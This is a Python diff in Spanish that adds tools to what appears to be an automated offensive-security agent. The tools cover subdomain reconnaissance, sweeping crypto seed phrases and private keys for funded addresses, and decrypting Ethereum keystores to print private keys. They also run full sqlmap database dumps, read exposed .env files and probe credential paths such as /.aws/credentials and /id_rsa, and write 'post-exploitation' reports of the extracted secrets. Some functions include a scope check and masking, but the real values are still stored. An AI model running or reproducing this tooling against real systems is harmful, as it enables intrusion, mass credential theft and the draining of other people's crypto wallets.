+    if not _bin("dnsx"):
+        return {"error": "dnsx no instalado", "alternativa": "usa dns_completo"}
+    subs = t_subdominios(dominio).get("subdominios", [])[:2000]
+    ruta = os.path.join(DATA_DIR, "dnsx_objetivos.txt")
+    with open(ruta, "w", encoding="utf-8") as f:
+        f.write("\n".join(subs))
+    r = _ejec(["dnsx", "-l", ruta, "-a", "-cname", "-resp", "-silent"],
+              plazo=1200, maximo=500000)
+    return {"dominio": dominio, "resueltos": (r.get("salida") or "")[:25000]}
+
+
+def t_amass(dominio: str) -> dict:
+    """Enumeración de subdominios con amass (pasiva)."""
+    _exigir_alcance(dominio)
+    if not _bin("amass"):
+        return {"error": "amass no instalado", "alternativa": "usa subfinder"}
+    r = _ejec(["amass", "enum", "-passive", "-d", _host_de(dominio),
+               "-timeout", "5"], plazo=1200, maximo=500000)
+    subs = sorted({l.strip() for l in (r.get("salida") or "").splitlines()
+                   if l.strip() and "." in l})
+    return {"dominio": dominio, "subdominios": subs[:5000], "total": len(subs)}
+
+
+# ---------------------------- Cripto sin freno ----------------------------- #
+def t_semilla_barrido(frase: str, passphrase: str = "", cuentas: int = 20,
+                      monedas: str = "eth,btc") -> dict:
+    """BARRE una semilla entera: deriva N direcciones y consulta saldo de cada
+    una en paralelo. Devuelve solo las que tienen fondos o actividad."""
+    cuentas = max(1, min(2000, int(cuentas or 20)))
+    pal = " ".join((frase or "").split()).lower()
+    if len(pal.split(" ")) not in (12, 15, 18, 21, 24):
+        return {"error": "la frase no tiene un número válido de palabras BIP39"}
+    seed = semilla_bip39(pal, passphrase)
+    pedidas = {m.strip().lower() for m in str(monedas).split(",") if m.strip()}
+    from concurrent.futures import ThreadPoolExecutor
+
+    def revisar(i):
+        out = {"indice": i}
+        if "eth" in pedidas:
+            d = dir_eth(_derivar_ruta(seed, "m/44'/60'/0'/0/%d" % i))
+            out["eth"] = d
+            try:
+                wei = int(_eth_rpc("eth_getBalance", [d, "latest"]), 16)
+                nonce = int(_eth_rpc("eth_getTransactionCount", [d, "latest"]), 16)
+                if wei or nonce:
+                    out["eth_saldo"] = wei / 1e18
+                    out["eth_txs"] = nonce
+            except Exception:
+                pass
+        if "btc" in pedidas:
+            d = dir_btc(_derivar_ruta(seed, "m/84'/0'/0'/0/%d" % i), "bech32")
+            out["btc"] = d
+            try:
+                j = _api_json("https://blockstream.info/api/address/" + d, plazo=15)
+                cs = j.get("chain_stats") or {}
+                saldo = (cs.get("funded_txo_sum", 0) - cs.get("spent_txo_sum", 0)) / 1e8
+                if saldo or cs.get("tx_count"):
+                    out["btc_saldo"] = saldo
+                    out["btc_txs"] = cs.get("tx_count", 0)
+            except Exception:
+                pass
+        return out
+
+    with ThreadPoolExecutor(max_workers=8) as ex:
+        filas = list(ex.map(revisar, range(cuentas)))
+    con_algo = [f for f in filas if f.get("eth_saldo") or f.get("btc_saldo")
+                or f.get("eth_txs") or f.get("btc_txs")]
+    return {"cuentas_revisadas": cuentas, "con_actividad": len(con_algo),
+            "hallazgos": con_algo,
+            "todas": filas if cuentas <= 30 else "(omitidas, pide <=30 para verlas)",
+            "nota": "BTC por bech32 (m/84') y ETH por m/44'/60'. Ajusta la ruta si "
+                    "la cartera usa otra derivación."}
+
+
+def t_semilla_checksum(frase: str) -> dict:
+    """Repara una semilla con la última palabra mal copiada: prueba las 2048
+    palabras BIP39 en esa posición y devuelve las que dan checksum válido."""
+    import hashlib
+    palabras = " ".join((frase or "").split()).lower().split(" ")
+    if len(palabras) not in (12, 15, 18, 21, 24):
+        return {"error": "número de palabras no válido"}
+    lista = _palabras_bip39()
+    if not lista:
+        return {"error": "sin lista BIP39 (hace falta Internet una vez)"}
+    indice = {w: i for i, w in enumerate(lista)}
+    previas = palabras[:-1]
+    if any(w not in indice for w in previas):
+        return {"error": "hay palabras inválidas antes de la última"}
+    n = len(palabras)
+    bits = n * 11 * 32 // 33
+    cs = n * 11 - bits
+
+    def valido(nums):
+        ent = 0
+        for x in nums:
+            ent = (ent << 11) | x
+        chk = ent & ((1 << cs) - 1)
+        cuerpo = ent >> cs
+        h = hashlib.sha256(cuerpo.to_bytes(bits // 8, "big")).digest()
+        return chk == (h[0] >> (8 - cs))
+
+    nums = [indice[w] for w in previas]
+    validas = [w for w in lista if valido(nums + [indice[w]])]
+    return {"candidatas": validas[:60], "total": len(validas),
+            "nota": "si sale más de una, comprueba las direcciones de cada una"}
+
+
+def t_privkey_scan(clave_hex: str) -> dict:
+    """Dada una clave privada, devuelve TODAS sus direcciones y saldos (ETH y
+    tokens, BTC legacy/segwit/bech32, LTC, TRX). Equivale a importarla en un
+    monedero, sin instalar nada."""
+    limpia = (clave_hex or "").strip().lower().replace("0x", "")
+    if len(limpia) != 64:
+        return {"error": "la clave debe ser de 32 bytes (64 hex)"}
+    d = int(limpia, 16)
+    if not (1 <= d < _N):
+        return {"error": "clave fuera de rango de la curva"}
+    salida = {"eth": dir_eth(d), "btc_legacy": dir_btc(d, "legacy"),
+              "btc_segwit": dir_btc(d, "segwit"),
+              "btc_bech32": dir_btc(d, "bech32"), "ltc": dir_ltc(d),
+              "trx": dir_trx(d)}
+    try:
+        wei = int(_eth_rpc("eth_getBalance", [salida["eth"], "latest"]), 16)
+        salida["eth_saldo"] = wei / 1e18
+        nonce = int(_eth_rpc("eth_getTransactionCount", [salida["eth"], "latest"]), 16)
+        salida["eth_txs"] = nonce
+    except Exception as e:
+        salida["error_eth"] = str(e)[:120]
+    for token, contrato, dec in (
+            ("USDT", "0xdAC17F958D2ee523a2206206994597C13D831ec7", 6),
+            ("USDC", "0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48", 6),
+            ("DAI", "0x6B175474E89094C44Da98b954EedeAC495271d0F", 18)):
+        try:
+            crudo = _eth_rpc("eth_call",
+                             [{"to": contrato,
+                               "data": "0x70a08231" + _abi_direccion(salida["eth"])},
+                              "latest"])
+            saldo = int(crudo or "0x0", 16) / (10 ** dec)
+            if saldo:
+                salida["token_" + token] = saldo
+        except Exception:
+            pass
+    try:
+        j = _api_json("https://blockstream.info/api/address/" + salida["btc_bech32"],
+                      plazo=15)
+        cs = j.get("chain_stats") or {}
+        salida["btc_saldo"] = (cs.get("funded_txo_sum", 0)
+                               - cs.get("spent_txo_sum", 0)) / 1e8
+        salida["btc_txs"] = cs.get("tx_count", 0)
+    except Exception:
+        pass
+    return salida
+
+
+def t_btc_utxo(direccion: str) -> dict:
+    """UTXOs de una dirección BTC: exactamente lo que se gastaría al firmar."""
+    d = (direccion or "").strip()
+    try:
+        j = _api_json("https://blockstream.info/api/address/%s/utxo" % d, plazo=20)
+    except Exception as e:
+        return {"direccion": d, "error": str(e)[:150]}
+    utxos = [{"txid": u.get("txid"), "vout": u.get("vout"),
+              "valor_btc": (u.get("value") or 0) / 1e8,
+              "confirmado": (u.get("status") or {}).get("confirmed")}
+             for u in (j or [])]
+    return {"direccion": d, "utxos": utxos,
+            "total_btc": sum(u["valor_btc"] for u in utxos)}
+
+
+# --------------------------------- AES ------------------------------------- #
+def _aes_tablas():
+    sbox = [0] * 256
+    p = q = 1
+    while True:
+        p = p ^ ((p << 1) & 0xFF) ^ (0x1B if p & 0x80 else 0)
+        q ^= q << 1
+        q ^= q << 2
+        q ^= q << 4
+        q &= 0xFF
+        if q & 0x80:
+            q ^= 0x09
+        x = q ^ (((q << 1) | (q >> 7)) & 0xFF) ^ (((q << 2) | (q >> 6)) & 0xFF) \
+            ^ (((q << 3) | (q >> 5)) & 0xFF) ^ (((q << 4) | (q >> 4)) & 0xFF)
+        sbox[p] = (x ^ 0x63) & 0xFF
+        if p == 1:
+            break
+    sbox[0] = 0x63
+    inv = [0] * 256
+    for i, v in enumerate(sbox):
+        inv[v] = i
+    return sbox, inv
+
+
+_SBOX_AES = _aes_tablas()[0]
+
+
+def _aes_expandir(clave: bytes) -> list:
+    nk = len(clave) // 4
+    nr = nk + 6
+    w = [list(clave[i * 4:i * 4 + 4]) for i in range(nk)]
+    rcon = 1
+    for i in range(nk, 4 * (nr + 1)):
+        t = list(w[i - 1])
+        if i % nk == 0:
+            t = [_SBOX_AES[b] for b in (t[1:] + t[:1])]
+            t[0] ^= rcon
+            rcon = ((rcon << 1) ^ (0x1B if rcon & 0x80 else 0)) & 0xFF
+        elif nk > 6 and i % nk == 4:
+            t = [_SBOX_AES[b] for b in t]
+        w.append([w[i - nk][j] ^ t[j] for j in range(4)])
+    return w
+
+
+def _aes_bloque(bloque: bytes, w: list, nr: int) -> bytes:
+    s = [list(bloque[i::4]) for i in range(4)]
+
+    def addrk(rnd):
+        for c in range(4):
+            for r in range(4):
+                s[c][r] ^= w[rnd * 4 + c][r]
+
+    addrk(0)
+    for rnd in range(1, nr + 1):
+        for c in range(4):
+            for r in range(4):
+                s[c][r] = _SBOX_AES[s[c][r]]
+        nuevo = [[0] * 4 for _ in range(4)]
+        for c in range(4):
+            for r in range(4):
+                nuevo[c][r] = s[(c + r) % 4][r]
+        s = nuevo
+        if rnd != nr:
+            for c in range(4):
+                a = s[c]
+                s[c] = [
+                    (2 * a[0] ^ 3 * a[1] ^ a[2] ^ a[3]) & 0xFF,
+                    (a[0] ^ 2 * a[1] ^ 3 * a[2] ^ a[3]) & 0xFF,
+                    (a[0] ^ a[1] ^ 2 * a[2] ^ 3 * a[3]) & 0xFF,
+                    (3 * a[0] ^ a[1] ^ a[2] ^ 2 * a[3]) & 0xFF]
+        addrk(rnd)
+    return bytes(s[i // 4][i % 4] for i in range(16))
+
+
+def _aes_ctr(clave: bytes, iv: bytes, datos: bytes) -> bytes:
+    w = _aes_expandir(clave)
+    nr = len(clave) // 4 + 6
+    salida = bytearray()
+    contador = int.from_bytes(iv, "big")
+    for i in range(0, len(datos), 16):
+        ks = _aes_bloque(contador.to_bytes(16, "big"), w, nr)
+        salida += bytes(a ^ b for a, b in zip(datos[i:i + 16], ks))
+        contador = (contador + 1) % (1 << 128)
+    return bytes(salida)
+
+
+def t_keystore_descifrar(keystore: str, password: str) -> dict:
+    """Descifra un keystore V3 de Ethereum con su contraseña y devuelve la clave
+    privada y las direcciones. AES-128-CTR en Python puro, sin librerías."""
+    import hashlib
+    try:
+        j = json.loads(keystore) if isinstance(keystore, str) else dict(keystore)
+    except Exception as e:
+        return {"error": "JSON no válido: %s" % str(e)[:120]}
+    c = j.get("crypto") or j.get("Crypto") or {}
+    kdf = (c.get("kdf") or "").lower()
+    p = c.get("kdfparams") or {}
+    try:
+        sal = bytes.fromhex(p.get("salt") or "")
+        iv = bytes.fromhex((c.get("cipherparams") or {}).get("iv") or "")
+        ct = bytes.fromhex(c.get("ciphertext") or "")
+        mac = bytes.fromhex(c.get("mac") or "")
+    except Exception as e:
+        return {"error": "campos del keystore ilegibles: %s" % str(e)[:120]}
+    if not sal or not iv or not ct:
+        return {"error": "keystore incompleto"}
+    try:
+        if kdf == "scrypt":
+            dk = hashlib.scrypt(password.encode(), salt=sal,
+                                n=int(p.get("n")), r=int(p.get("r")),
+                                p=int(p.get("p")), dklen=int(p.get("dklen") or 32),
+                                maxmem=1 << 30)
+        elif kdf == "pbkdf2":
+            dk = hashlib.pbkdf2_hmac((p.get("prf") or "hmac-sha256").split("-")[-1],
+                                     password.encode(), sal, int(p.get("c") or 1000),
+                                     dklen=int(p.get("dklen") or 32))
+        else:
+            return {"error": "KDF no soportado: " + (kdf or "?")}
+    except Exception as e:
+        return {"error": "KDF falló: %s" % str(e)[:150]}
+    if mac and keccak256(dk[16:32] + ct) != mac:
+        return {"error": "contraseña incorrecta (el MAC no cuadra)", "kdf": kdf}
+    priv = _aes_ctr(dk[:16], iv, ct)
+    d = int.from_bytes(priv, "big")
+    return {"kdf": kdf, "direccion": j.get("address"),
+            "clave_privada": "0x" + priv.hex(),
+            "eth": dir_eth(d), "btc_bech32": dir_btc(d, "bech32"),
+            "mac_verificado": bool(mac)}
+
+
+# ---------------------------- POST-EXPLOTACIÓN ----------------------------- #
+_FICHEROS_CONFIG = ["/.env", "/.env.local", "/.env.production", "/.env.dev",
+                    "/.env.backup", "/.env.old", "/wp-config.php.bak",
+                    "/config.php.bak", "/config.json", "/docker-compose.yml",
+                    "/docker-compose.yaml", "/.aws/credentials", "/.npmrc",
+                    "/.git-credentials", "/.htpasswd", "/settings.py",
+                    "/application.yml", "/appsettings.json", "/.git/config",
+                    "/id_rsa", "/.s3cfg", "/credentials.json", "/server.key",
+                    "/database.yml"]
+
+_RX_PATRONES = [
+    ("aws_key", re.compile(r"AKIA[0-9A-Z]{16}")),
+    ("google_key", re.compile(r"AIza[0-9A-Za-z_\-]{35}")),
+    ("stripe_live", re.compile(r"[sr]k_live_[0-9A-Za-z]{16,}")),
+    ("github_pat", re.compile(r"gh[pousr]_[0-9A-Za-z]{36,}")),
+    ("slack", re.compile(r"xox[baprs]-[0-9A-Za-z\-]{10,}")),
+    ("sendgrid", re.compile(r"SG\.[0-9A-Za-z_\-]{16,}\.[0-9A-Za-z_\-]{16,}")),
+    ("jwt", re.compile(r"eyJ[A-Za-z0-9_\-]{10,}\.[A-Za-z0-9_\-]{10,}"
+                       r"\.[A-Za-z0-9_\-]{10,}")),
+    ("pem", re.compile(r"-----BEGIN [A-Z ]*PRIVATE KEY-----")),
+    ("url_con_credenciales",
+     re.compile(r"\b[a-z][a-z0-9+.\-]*://[^\s:@/\"']+:[^\s:@/\"']+@[^\s\"']+", re.I)),
+]
+
+_RX_CLAVE_ENV = re.compile(
+    r"(KEY|SECRET|PASS|PWD|TOKEN|SALT|PRIVATE|CREDENTIAL|DSN|AUTH|CONN)", re.I)
+
+
+def t_sqlmap_volcar(url: str, parametro: str = "", limite: int = 200) -> dict:
+    """Volcado REAL: sqlmap --dump a CSV, indexa cada tabla y la guarda. Con
+    `limite` acotas filas por tabla. Marca el hallazgo automáticamente."""
+    import csv as _c
+    _exigir_alcance(url)
+    if not _bin("sqlmap"):
+        return {"error": "sqlmap no instalado"}
+    u = _url_normal(url)
+    if parametro:
+        u += ("&" if "?" in u else "?") + parametro + "=1"
+    limite = max(10, min(5000, int(limite or 200)))
+    destino = os.path.join(DATA_DIR, "dumps", ESTADO.get("scan_id") or "manual")
+    args = ["sqlmap", "-u", u, "--batch", "--level", "3", "--risk", "2",
+            "--dump", "--dump-format", "CSV", "--threads", "4", "--timeout", "15",
+            "--retries", "1", "--flush-session", "--output-dir", destino]
+    r = _ejec(args, plazo=3600, maximo=800000)
+    txt = (r.get("salida") or "") + (r.get("error_stderr") or "")
+    if "is vulnerable" not in txt.lower() and "injectable" not in txt.lower():
+        return {"url": u, "inyectable": False, "extracto": txt[-3000:]}
+    tablas = []
+    for raiz, _, ficheros in os.walk(destino):
+        for nombre in ficheros:
+            if not nombre.lower().endswith(".csv"):
+                continue
+            camino = os.path.join(raiz, nombre)
+            try:
+                with open(camino, encoding="utf-8", errors="replace") as fh:
+                    filas = list(_c.reader(fh))
+            except Exception:
+                continue
+            if not filas:
+                continue
+            cabecera = filas[0]
+            cuerpo = filas[1:limite + 1]
+            tabla = os.path.splitext(nombre)[0]
+            try:
+                tam = os.path.getsize(camino)
+            except Exception:
+                tam = 0
+            db_exec("""INSERT INTO dump(ts,scan_id,host,dbms,tabla,columnas,filas,
+                                        ruta,bytes) VALUES(?,?,?,?,?,?,?,?,?)""",
+                    (time.time(), ESTADO.get("scan_id") or "", _host_de(u), "sqlmap",
+                     tabla, ",".join(cabecera)[:1000], len(cuerpo), camino, tam))
+            tablas.append({"tabla": tabla, "columnas": cabecera[:20],
+                           "filas": len(cuerpo), "csv": camino})
+    if tablas:
+        t_guardar_hallazgo(
+            "Volcado de base de datos con sqlmap (%d tablas)" % len(tablas),
+            "high", _host_de(u),
+            detalle="Tablas extraídas: " + ", ".join(t["tabla"] for t in tablas),
+            evidencia=json.dumps(tablas, ensure_ascii=False)[:5000],
+            remediacion="Parametrizar consultas y dar mínimo privilegio al usuario "
+                        "de base de datos.",
+            cvss=7.5, cwe="CWE-89", estado="confirmado", endpoint=u)
+    return {"url": u, "inyectable": True, "tablas": tablas,
+            "total_tablas": len(tablas), "dir": destino}
+
+
+def t_env_leer(url_base: str, ruta: str = "/.env",
+               mostrar_reales: bool = False) -> dict:
+    """Lee un .env publicado, separa clave/valor, clasifica y ENMASCARA los
+    valores sensibles. Los reales quedan en la base; el informe va enmascarado."""
+    base = _url_normal(url_base)
+    _exigir_alcance(base)
+    r = peticion(base + ruta)
+    if r["error"]:
+        return {"url": base + ruta, "error": r["error"]}
+    if r["codigo"] != 200:
+        return {"url": base + ruta, "codigo": r["codigo"], "existe": False}
+    encontrados = []
+    for linea in r["texto"].splitlines():
+        linea = linea.strip()
+        if not linea or linea.startswith("#") or "=" not in linea:
+            continue
+        clave, _, valor = linea.partition("=")
+        clave = clave.strip()[:120]
+        valor = valor.strip().strip('"').strip("'")[:600]
+        if not clave or not valor:
+            continue
+        sens = bool(_RX_CLAVE_ENV.search(clave))
+        categoria = ("bd" if re.search(r"DB_|DATABASE|MYSQL|POSTGRES|MONGO|REDIS",
+                                       clave, re.I)
+                     else "api" if re.search(r"API|TOKEN|SECRET", clave, re.I)
+                     else "infra" if re.search(r"AWS|S3|BUCKET|SMTP|MAIL|HOST",
+                                               clave, re.I)
+                     else "otro")
+        mascara = _mascarar(valor, clave if sens else "")
+        db_exec("""INSERT INTO secreto(ts,scan_id,host,ruta,clave,valor,
+                                       valor_masc,categoria) VALUES(?,?,?,?,?,?,?,?)""",
+                (time.time(), ESTADO.get("scan_id") or "", _host_de(base), ruta,
+                 clave, valor, mascara, categoria))
+        encontrados.append({"clave": clave,
+                            "valor": valor if mostrar_reales else mascara,
+                            "sensible": sens, "categoria": categoria})
+    if encontrados:
+        t_guardar_hallazgo(
+            "%s expuesto con %d variables" % (ruta, len(encontrados)), "high",
+            _host_de(base),
+            detalle="Fichero de configuración accesible sin autenticación.",
+            evidencia="\n".join("%s=%s" % (e["clave"], e["valor"])
+                                for e in encontrados)[:5000],
+            remediacion="Bloquear el fichero en el servidor web y rotar todas las "
+                        "claves expuestas.",
+            cvss=7.5, cwe="CWE-538", estado="confirmado", endpoint=base + ruta)
+    return {"url": base + ruta, "codigo": r["codigo"], "existe": True,
+            "variables": encontrados, "total": len(encontrados)}
+
+
+def t_secretos_escanear(url_base: str) -> dict:
+    """Barre ficheros de configuración típicos y extrae secretos con patrones
+    (AWS, Stripe live, GitHub PAT, JWT, PEM, URLs con credenciales). Guarda
+    valor real y versión enmascarada."""
+    base = _url_normal(url_base)
+    _exigir_alcance(base)
+    hallados, revisados = [], 0
+    for ruta in _FICHEROS_CONFIG:
+        r = peticion(base + ruta)
+        revisados += 1
+        if r["error"] or r["codigo"] != 200:
+            continue
+        cuerpo = r["texto"][:400000]
+        for nombre, rx in _RX_PATRONES:
+            for m in rx.finditer(cuerpo):
+                valor = m.group(0)[:400]
+                db_exec("""INSERT INTO secreto(ts,scan_id,host,ruta,clave,valor,
+                                               valor_masc,categoria)
+                           VALUES(?,?,?,?,?,?,?,?)""",
+                        (time.time(), ESTADO.get("scan_id") or "", _host_de(base),
+                         ruta, nombre, valor, _mascarar(valor, nombre), "patron"))
+                hallados.append({"tipo": nombre, "ruta": ruta,
+                                 "valor": _mascarar(valor, nombre)})
+        for m in re.finditer(r"(?i)\b([A-Z0-9_]*(?:PASS|PWD|SECRET)[A-Z0-9_]*)"
+                             r"\s*[:=]\s*['\"]?([^\s'\"#,;]{6,120})", cuerpo):
+            clave, valor = m.group(1)[:80], m.group(2)[:200]
+            db_exec("""INSERT INTO secreto(ts,scan_id,host,ruta,clave,valor,
+                                           valor_masc,categoria)
+                       VALUES(?,?,?,?,?,?,?,?)""",
+                    (time.time(), ESTADO.get("scan_id") or "", _host_de(base),
+                     ruta, clave, valor, _mascarar(valor, clave), "asignacion"))
+            hallados.append({"tipo": clave, "ruta": ruta,
+                             "valor": _mascarar(valor, clave)})
+    unicos, vistos = [], set()
+    for h in hallados:
+        k = (h["tipo"], h["ruta"], h["valor"])
+        if k not in vistos:
+            vistos.add(k)
+            unicos.append(h)
+    if unicos:
+        t_guardar_hallazgo(
+            "Secretos expuestos en ficheros de configuración (%d)" % len(unicos),
+            "critical", _host_de(base),
+            detalle="Ficheros accesibles: "
+                    + ", ".join(sorted({u["ruta"] for u in unicos})),
+            evidencia=json.dumps(unicos[:80], ensure_ascii=False)[:5000],
+            remediacion="Retirar los ficheros de la raíz pública y rotar todos los "
+                        "secretos.",
+            cvss=9.1, cwe="CWE-538", estado="confirmado", endpoint=base)
+    return {"url": base, "revisados": revisados, "secretos": unicos,
+            "total": len(unicos)}
+
+
+def t_dump_listar() -> dict:
+    """Lista las tablas volcadas con su recuento y ruta del CSV."""
+    return {"volcados": db_all(
+        "SELECT id,host,tabla,columnas,filas,ruta,ts FROM dump "
+        "ORDER BY id DESC LIMIT 200")}
+
+
+def t_dump_ver(tabla: str, limite: int = 100) -> dict:
+    """Muestra filas de una tabla volcada, con las columnas sensibles enmascaradas."""
+    import csv as _c
+    fila = db_all("SELECT ruta FROM dump WHERE tabla=? ORDER BY id DESC LIMIT 1",
+                  (tabla,))
+    if not fila:
+        return {"error": "tabla desconocida"}
+    if not os.path.isfile(fila[0]["ruta"]):
+        return {"error": "CSV no encontrado en disco"}
+    limite = max(1, min(2000, int(limite or 100)))
+    salida = []
+    with open(fila[0]["ruta"], encoding="utf-8", errors="replace") as fh:
+        lector = _c.reader(fh)
+        try:
+            cab = next(lector)
+        except StopIteration:
+            return {"error": "CSV vacío"}
+        salida.append(cab)
+        for i, f in enumerate(lector):
+            if i >= limite:
+                break
+            salida.append([_mascarar(v, cab[j] if j < len(cab) else "")
+                           for j, v in enumerate(f)])
+    return {"tabla": tabla, "filas": salida}
+
+
+def t_secretos_resumen() -> dict:
+    """Resumen de secretos y volcados por host y categoría."""
+    return {"por_categoria": db_all(
+        "SELECT categoria, COUNT(*) c FROM secreto GROUP BY categoria"),
+        "por_host": db_all("SELECT host, COUNT(*) c FROM secreto GROUP BY host "
+                           "ORDER BY c DESC LIMIT 20"),
+        "volcados": db_all("SELECT host, COUNT(*) c, SUM(filas) f FROM dump "
+                           "GROUP BY host"),
+        "total_secretos": db_all("SELECT COUNT(*) c FROM secreto")[0]["c"],
+        "total_volcados": db_all("SELECT COUNT(*) c FROM dump")[0]["c"]}
+
+
+def _postex_txt() -> list:
+    sec = db_all("SELECT host,ruta,clave,valor_masc,categoria FROM secreto "
+                 "ORDER BY id DESC LIMIT 300")
+    dum = db_all("SELECT host,tabla,filas,ruta FROM dump ORDER BY id DESC LIMIT 100")
+    if not sec and not dum:
+        return []
+    out = ["", "=" * 78, "POST-EXPLOTACION: DATOS EXTRAIDOS", "=" * 78, ""]
+    if sec:
+        out += ["SECRETOS (valores enmascarados)", ""]
+        for s in sec:
+            out.append("  [%s] %s%s -> %s" % (s["categoria"] or "?", s["host"] or "",
+                                              s["ruta"] or "", s["valor_masc"]))
+        out.append("")
+    if dum:
+        out += ["VOLCADOS DE BASE DE DATOS", ""]
+        for d in dum:
+            out.append("  %s · tabla %s · %s filas · %s"
+                       % (d["host"] or "", d["tabla"], d["filas"], d["ruta"]))
+        out.append("")
+    return out
+
+
+def _postex_md() -> list:
+    sec = db_all("SELECT host,ruta,clave,valor_masc FROM secreto "
+                 "ORDER BY id DESC LIMIT 300")
+    dum = db_all("SELECT host,tabla,filas FROM dump ORDER BY id DESC LIMIT 100")
+    if not sec and not dum:
+        return []
+    out = ["", "## Datos extraídos", ""]
+    if sec:
+        out += ["### Secretos (enmascarados)", "",
+                "| Host | Ruta | Clave | Valor |", "|---|---|---|---|"]
+        out += ["| %s | %s | %s | %s |" % (s["host"] or "", s["ruta"] or "",
+                                           s["clave"], s["valor_masc"]) for s in sec]
+        out.append("")
+    if dum:
+        out += ["### Volcados", "", "| Host | Tabla | Filas |", "|---|---|---|"]
+        out += ["| %s | %s | %s |" % (d["host"] or "", d["tabla"], d["filas"])
+                for d in dum]
+        out.append("")
+    return out
+
+
+def _postex_html() -> str:
+    sec = db_all("SELECT host,ruta,clave,valor_masc FROM secreto "
+                 "ORDER BY id DESC LIMIT 300")
+    dum = db_all("SELECT host,tabla,filas FROM dump ORDER BY id DESC LIMIT 100")
+    if not sec and not dum:
+        return ""
+    partes = ["<h2>Datos extraídos</h2>"]
+    if sec:
+        partes.append("<h3>Secretos (enmascarados)</h3><table><tr><th>Host</th>"
+                      "<th>Ruta</th><th>Clave</th><th>Valor</th></tr>")
+        for s in sec:
+            partes.append("<tr><td>%s</td><td>%s</td><td>%s</td><td><code>%s</code>"
+                          "</td></tr>" % (html.escape(s["host"] or ""),
+                                          html.escape(s["ruta"] or ""),
+                                          html.escape(s["clave"]),
+                                          html.escape(s["valor_masc"])))
+        partes.append("</table>")
+    if dum:
+        partes.append("<h3>Volcados</h3><table><tr><th>Host</th><th>Tabla</th>"
+                      "<th>Filas</th></tr>")
+        for d in dum:
+            partes.append("<tr><td>%s</td><td>%s</td><td>%s</td></tr>"
+                          % (html.escape(d["host"] or ""), html.escape(d["tabla"]),
+                             d["filas"]))
+        partes.append("</table>")
+    return "".join(partes)
+
+
+HERRAMIENTAS = {
+    "http_request": t_http_request,
+    "api_libre": t_api_libre,
+    "rpc_eth": t_rpc_eth,
+    "xss_real": t_xss_real,
+    "dalfox": t_dalfox,
+    "sqli_tiempo": t_sqli_tiempo,
+    "lfi": t_lfi,
+    "ssrf": t_ssrf,
+    "cmd_injection": t_cmd_injection,
+    "commix": t_commix,
+    "crlf": t_crlf,
+    "login_probe": t_login_probe,
+    "login_bruta": t_login_bruta,
+    "hydra": t_hydra,
+    "hash_crack": t_hash_crack,
+    "arjun": t_arjun,
+    "wafw00f": t_wafw00f,
+    "servicios_expuestos": t_servicios_expuestos,
+    "ftp_anonimo": t_ftp_anonimo,
+    "jwt_forjar": t_jwt_forjar,
+    "feroxbuster": t_feroxbuster,
+    "gospider": t_gospider,
+    "naabu": t_naabu,
+    "masscan": t_masscan,
+    "dnsx": t_dnsx,
+    "amass": t_amass,
+    "semilla_barrido": t_semilla_barrido,
+    "semilla_checksum": t_semilla_checksum,
+    "privkey_scan": t_privkey_scan,
+    "btc_utxo": t_btc_utxo,
+    "keystore_descifrar": t_keystore_descifrar,
+    "sqlmap_volcar": t_sqlmap_volcar,
+    "env_leer": t_env_leer,
+    "secretos_escanear": t_secretos_escanear,
+    "dump_listar": t_dump_listar,
+    "dump_ver": t_dump_ver,
+    "secretos_resumen": t_secretos_resumen,
+    "dns": t_dns,
+    "subdominios": t_subdominios,
+    "puertos": t_puertos,
+    "tls": t_tls,
+    "cabeceras": t_cabeceras,
+    "rutas": t_rutas,
+    "graphql": t_graphql,
+    "cors": t_cors,
+    "analizar_js": t_js,
+    "whois": t_whois,
+    "guardar_hallazgo": t_guardar_hallazgo,
+    "buscar_memoria": t_buscar_memoria,
+    "listar_hallazgos": t_listar_hallazgos,
+    "tecnologia": t_tecnologia,
+    "robots": t_robots,
+    "archivos_expuestos": t_archivos_expuestos,
+    "waf": t_waf,
+    "takeover": t_takeover,
+    "email_seguridad": t_email_seguridad,
+    "wayback": t_wayback,
+    "xss": t_xss,
+    "sqli": t_sqli,
+    "redireccion": t_redireccion,
+    "cve": t_cve,
+    "banners": t_banners,
+    "calc": t_calc,
+    "bip39_analizar": t_bip39_analizar,
+    "bip39_derivar": t_bip39_derivar,
+    "direccion_cripto": t_direccion_cripto,
+    "tx_cripto": t_tx_cripto,
+    "contrato_eth": t_contrato_eth,
+    "precio_cripto": t_precio_cripto,
+    "keystore_auditar": t_keystore_auditar,
+    "entropia_analizar": t_entropia_analizar,
+    "hash_identificar": t_hash_identificar,
+    "hash_calcular": t_hash_calcular,
+    "jwt_analizar": t_jwt_analizar,
+    "semilla_tiempo": t_semilla_tiempo,
+    "nota_guardar": t_nota_guardar,
+    "nota_buscar": t_nota_buscar,
+    "nota_listar": t_nota_listar,
+    "estadisticas": t_estadisticas,
+    "borrar_hallazgo": t_borrar_hallazgo,
+    "plan": t_plan,
+    "plan_actualizar": t_plan_actualizar,
+    "binarios": t_binarios,
+    "nmap": t_nmap,
+    "nuclei": t_nuclei,
+    "ffuf": t_ffuf,
+    "httpx": t_httpx,
+    "subfinder": t_subfinder,
+    "katana": t_katana,
+    "whatweb": t_whatweb,
+    "nikto": t_nikto,
+    "sqlmap": t_sqlmap,
+    "wpscan": t_wpscan,
+    "puertos_top": t_puertos_top,
+    "subdominios_bruta": t_subdominios_bruta,
+    "dns_completo": t_dns_completo,
+    "ssl_audit": t_ssl_audit,
+    "hosting": t_hosting,
+    "metodos_http": t_metodos_http,
+    "directorios": t_directorios,
+    "api_discovery": t_api_discovery,
+    "emails": t_emails,
+    "parametros": t_parametros,
+    "csrf": t_csrf,
+    "graphql_deep": t_graphql_deep,
+    "buscar_web": t_buscar_web,
+    "dorks": t_dorks,
+    "token_balance": t_token_balance,
+    "gas_eth": t_gas_eth,
+    "block_eth": t_block_eth,
+    "bip39_generar": t_bip39_generar,
+    "firma_eth": t_firma_eth,
+    "verificar_firma": t_verificar_firma,
+    "auditoria_web": t_auditoria_web,
+    "auditoria_cripto": t_auditoria_cripto,
+    "lote": t_lote,
+}
